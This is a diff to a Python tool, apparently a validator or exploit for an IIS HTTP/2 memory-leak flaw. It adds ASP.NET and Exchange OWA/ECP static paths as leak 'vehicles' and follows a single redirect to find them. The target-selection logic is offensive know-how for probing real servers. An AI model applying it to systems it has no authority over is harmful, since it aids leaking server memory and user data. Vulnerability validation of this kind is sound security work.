@@ -31,7 +31,16 @@ except ImportError:
 
 UA = "iis2bleed-validacion/1.0"
 VEHICLES = ["/_IISSTART.png", "/iisstart.png", "/favicon.ico", "/css/site.css",
-            "/js/site.js", "/images/logo.png", "/img/logo.png", "/logo.png"]
+            "/js/site.js", "/images/logo.png", "/img/logo.png", "/logo.png",
+            "/Content/bootstrap.min.css", "/Content/site.css", "/Content/Site.css",
+            "/Scripts/jquery-3.3.1.min.js", "/Scripts/jquery-1.10.2.min.js", "/Scripts/bootstrap.min.js",
+            "/bundles/jquery", "/bundles/bootstrap", "/bundles/MsAjaxJs",
+            # Exchange OWA/ECP: suele requerir la version exacta en la ruta; se
+            # intentan los nombres sin version (algunos despliegues los exponen
+            # igual via un alias) y se sigue una redireccion para llegar a ellos.
+            "/owa/favicon.ico", "/ecp/favicon.ico", "/owa/auth/favicon.ico",
+            "/Microsoft-Server-ActiveSync/favicon.ico"]
+FOLLOW_REDIRECT_ONCE = True
 MIN_VEHICLE, MAX_VEHICLE = 4096, 256 * 1024
 N_SWEEP = [256, 1024, 4096, 16384, 65536]
 
@@ -139,6 +148,21 @@ def find_vehicle(cli, verbose):
             if verbose: print(f"  vehiculo elegido: {path} ({len(body)} bytes)")
             return path, body
         if verbose: print(f"  {path}: status={st} size={len(body) if st==200 else '-'}")
+        # Sigue una redireccion same-path-ish: algunos sitios 302 todo a un login,
+        # pero el propio Location a veces apunta a un recurso estatico cacheable
+        # (p.ej. /owa/ -> /owa/auth/<version>/themes/resources/...).
+        if FOLLOW_REDIRECT_ONCE and st in (301, 302, 303, 307, 308):
+            loc = hdr.get("location", "")
+            if loc.startswith("/") and loc != path:
+                try:
+                    st2, hdr2, body2 = cli.request(loc)
+                except H2Error as e:
+                    if verbose: print(f"    -> {loc}: error {e}")
+                    continue
+                if st2 == 200 and MIN_VEHICLE <= len(body2) <= MAX_VEHICLE:
+                    if verbose: print(f"  vehiculo elegido (via redireccion): {loc} ({len(body2)} bytes)")
+                    return loc, body2
+                if verbose: print(f"    -> {loc}: status={st2} size={len(body2) if st2==200 else '-'}")
     return None, None
 
 
